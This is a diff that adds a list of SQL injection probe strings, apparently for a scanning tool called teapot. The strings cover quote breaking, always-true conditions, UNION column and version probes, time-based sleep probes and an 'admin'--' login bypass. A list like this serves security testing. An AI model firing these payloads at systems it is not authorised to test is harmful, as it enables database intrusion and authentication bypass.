@@ -1,0 +1,39 @@
+# sqli: SQL injection probes for a parameter that reaches a query.
+# Written for teapot from generic, well-known SQL shapes. Every probe only
+# breaks quoting, changes a condition, reads a version or sleeps for two
+# seconds at most; none changes or removes data.
+'
+"
+`
+')
+")
+\
+''
+'--
+' --
+' #
+' OR '1'='1
+' OR '1'='1'--
+' OR 1=1--
+" OR "1"="1
+" OR 1=1--
+') OR ('1'='1
+' AND '1'='2
+' AND 1=1--
+' AND 1=2--
+1 OR 1=1
+1 AND 1=2
+1' ORDER BY 1--
+1' ORDER BY 100--
+' UNION SELECT NULL--
+' UNION SELECT NULL,NULL--
+' UNION SELECT NULL,NULL,NULL--
+' UNION SELECT @@version--
+' UNION SELECT version()--
+' AND SLEEP(2)--
+1' AND SLEEP(2)--
+'; SELECT pg_sleep(2)--
+'; WAITFOR DELAY '0:0:2'--
+' AND (SELECT 1 FROM (SELECT SLEEP(2))a)--
+' || (SELECT 1)||'
+admin'--
